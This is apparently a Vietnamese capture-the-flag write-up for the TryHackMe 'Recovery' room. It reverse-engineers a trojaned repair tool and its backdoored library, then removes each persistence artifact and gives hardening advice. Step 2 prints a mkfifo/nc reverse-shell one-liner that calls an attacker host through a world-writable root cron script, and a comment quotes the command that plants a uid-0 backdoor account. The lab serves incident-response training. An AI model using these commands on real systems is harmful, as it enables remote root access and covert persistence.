@@ -1,0 +1,144 @@
+---
+title: 'Recovery'
+description: "Một box reverse-engineering / incident-response: decompile một 'fixutil' độc hại và backdoor liblogging.so của nó để tìm từng cơ chế persistence, tái dụng chính cron root ghi được của attacker để có root shell, rồi remediation từng artifact (bashrc, cron, library, authorized_keys, user uid-0, web file mã hoá XOR) để lấy flag."
+date: 2026-03-19
+platform: tryhackme
+room: 'Recovery'
+roomUrl: 'https://tryhackme.com/room/recovery'
+difficulty: medium
+tags:
+  - 'reverse-engineering'
+  - 'scheduled-tasks'
+  - 'crypto'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'supply chain backdoor'
+  - 'writable scheduled task'
+  - 'hardcoded credentials'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Recovery" trên TryHackMe — một box reverse-engineering và incident-response bất thường. Một server bị xâm phạm chạy một_ _`fixutil`_ _độc hại đã tự backdoor qua_ _`/bin/admin`_ _và một_ _`liblogging.so`_ _bị trojan hoá. Ta decompile chuỗi, tái dụng chính cron root ghi được của attacker để có root shell, rồi remediation từng artifact persistence; mỗi lần dọn dẹp được một flag trên trang recovery._
+
+> Recovery là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Flag được lấy trên trang recovery theo từng remediation và hiển thị dưới dạng `THM{<redacted>}`; hash user root cắm vào hiển dưới dạng `<redacted>`. Các chuỗi malware của attacker và khóa XOR recovery được giữ vì chúng là thứ bài học dạy.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+SSH với tư cách `alex` tuôn ra một “YOU DIDN'T SAY THE MAGIC WORD!” vô hạn — một loop mà malware thêm vào `.bashrc`; bypass bằng `ssh -t '/bin/sh'` → kéo `fixutil` về và reverse (Ghidra): nó đầu độc `.bashrc`, đổi **`liblogging.so`** bằng một trojan, và chạy `/bin/admin` (một backdoor `setresuid(0)` mà `LogIncorrectAttempt` của nó triển khai persistence) → persistence đó ghi một **`/opt/brilliant_script.sh`** **ghi được cho mọi người, chạy bởi root qua** **`/etc/cron.d/evil`** — tái dụng nó thành một reverse shell để có **root** → rồi **remediation từng artifact** để lấy flag: dọn `.bashrc`, vô hiệu hoá cron/kill-script, khôi phục `liblogging.so` thật, gỡ key attacker khỏi `/root/.ssh/authorized_keys`, xóa user **uid-0** **`security`** cắm vào, và XOR-decrypt các web file bằng khóa trong `/opt/.fixutil/backup.txt`.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH (creds của alex được cấp), Apache, một trang recovery nginx “Help Alex!” trên 1337, và một SSH thứ hai:
+
+```text
+22/tcp    open  ssh    OpenSSH 7.9p1 Debian
+80/tcp    open  http   Apache 2.4.43
+1337/tcp  open  http   nginx 1.14.0   # "Help Alex!" — the flag/recovery page
+65499/tcp open  ssh    OpenSSH 7.6p1 Ubuntu
+```
+
+Đăng nhập với tư cách `alex` cuộn một thông báo vô hạn — mảnh malware đầu tiên.
+
+### **Lỗ hổng**
+
+Box này đảo ngược luồng thông thường: bạn là người responder. Một “công cụ sửa chữa” độc hại (`fixutil`) đã xếp lớp persistence khắp `.bashrc`, một shared library trojan hoá, một admin backdoor kiểu SUID, một cron root, SSH key, một tài khoản uid-0 ẩn, và web file mã hoá XOR. Reverse chuỗi cho bạn biết chính xác cái gì cần hoàn tác.
+
+<Callout type="insight">
+
+Hai thứ làm việc này khả thi. Thứ nhất, `ssh -t '/bin/sh'` chạy một lệnh _trước_ login shell, tránh loop `.bashrc` bị đầu độc. Thứ hai, persistence của attacker chính là **lỗi leo thang đặc quyền**: `LogIncorrectAttempt` (bên trong trojan `liblogging.so`) ghi `/opt/brilliant_script.sh` **ghi được cho mọi người** và một entry `/etc/cron.d/evil` chạy nó **dưới root mỗi phút**. Ghi đè script đó bằng một reverse shell và chính kill-switch của attacker trao bạn root — mà bạn cần để dọn mọi thứ còn lại.
+
+</Callout>
+
+### **Bước 0 — lấy một shell dùng được, reverse malware**
+
+```text
+ssh alex@$IP -t '/bin/sh'           # dodge the .bashrc loop
+scp alex@$IP:~/fixutil ./           # reverse in Ghidra
+# fixutil main(): appends a while-loop to /home/alex/.bashrc,
+#   replaces /lib/x86_64-linux-gnu/liblogging.so with a trojan,
+#   runs `echo pwned | /bin/admin`
+# /bin/admin: setresuid(0); hardcoded-password check; calls LogIncorrectAttempt() in liblogging.so
+```
+
+### **Bước 1 — flag 0: dọn loop .bashrc**
+
+Gỡ dòng `while :; do echo ...; done &` được thêm vào khỏi `/home/alex/.bashrc` (scp một bản sạch về). Trang recovery nhả ra **flag 0**.
+
+### **Bước 2 — flag 1: cron root ghi được → root shell**
+
+`LogIncorrectAttempt` ghi một bash-killer và lên lịch nó dưới root:
+
+```text
+# /opt/brilliant_script.sh (world-writable, run by /etc/cron.d/evil as root every minute)
+# repurpose it into a reverse shell:
+echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 1234 >/tmp/f' > /opt/brilliant_script.sh
+nc -lvnp 1234   # ~1 min later -> root shell
+```
+
+Vô hiệu hoá kill-script/cron nhả ra **flag 1** (và cho ta root cho phần còn lại).
+
+### **Bước 3 — flag 2–4: khôi phục file, key, và user**
+
+Từ root, hoàn tác persistence còn lại mà decompile tiết lộ:
+
+```text
+# flag 2 - restore the original library (fixutil saved it as oldliblogging.so):
+mv /lib/x86_64-linux-gnu/oldliblogging.so /lib/x86_64-linux-gnu/liblogging.so
+# flag 3 - remove the attacker's key:
+rm -f /root/.ssh/authorized_keys   # (drops the planted 'ssh-rsa ... root@recovery')
+# flag 4 - delete the planted uid-0 backdoor account 'security':
+#   (useradd --non-unique -u 0 -g 0 security, password hash <redacted>)
+userdel -f security
+```
+
+### **Bước 4 — flag 5: XOR-decrypt các web file**
+
+`XOREncryptWebFiles` XOR các file trong `/usr/local/apache2/htdocs` với một khóa mà nó tiện lợi log vào `/opt/.fixutil/backup.txt`. Khôi phục khóa và giải mã:
+
+```text
+cat /opt/.fixutil/backup.txt        # XOR key: AdsipPewFlfkmll
+# repeating-key XOR each encrypted file back to plaintext, then restore index.html / reallyimportant.txt / todo.html
+```
+
+Khôi phục nội dung web nhả ra **flag 5**.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.1** (`AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`). Một tiện ích “sửa chữa” trojan hoá thiết lập persistence sâu, mức root — một shell profile bị đầu độc, một shared library và admin binary backdoor, một tài khoản uid-0 cắm vào, SSH key bị ghi đè, và nội dung web mã hoá XOR. Cron root ghi được của chính malware là một đường leo thang đặc quyền, nghĩa là bất kỳ user quyền thấp nào sửa được nó đều có root. Xâm phạm host hoàn toàn và giả mạo dữ liệu.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ chạy các công cụ “fix” không đáng tin dưới một user đặc quyền**; xác minh binary và nguồn trước khi thực thi.
+- **Đặt script theo lịch thuộc root và không ghi được.** Một `/opt/brilliant_script.sh` ghi được cho mọi người chạy bởi cron root là một privesc tức thì.
+- **Baseline và giám sát** `.bashrc`, shared library, `/root/.ssh/authorized_keys`, `/etc/passwd` (tài khoản uid-0) và các thư mục cron; file-integrity monitoring bắt đúng loại persistence này.
+- **Sau khi bị xâm phạm, dựng lại từ media sạch đã biết** — gỡ artifact thủ công (như làm ở lab này) hiếm khi đảm bảo diệt sạch hoàn toàn.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **`ssh -t '/bin/sh'`** **tránh một login shell bị đầu độc.** Một lệnh chạy trước `.bashrc`.
+- **Reverse malware để tìm persistence.** `fixutil` → `/bin/admin` → `liblogging.so` ánh xạ mọi artifact.
+- **Backdoor có thể là privesc.** Một cron root ghi được do attacker cắm vào trao ta root.
+- **XOR với một khóa bị log là đảo ngược tầm thường** — malware tự lưu khóa recovery của chính nó.
+
+Recovery là một box hơi hướng blue-team thú vị: reverse cuộc tấn công, rồi hoàn tác nó sạch sẽ. Cảm ơn đã đọc.
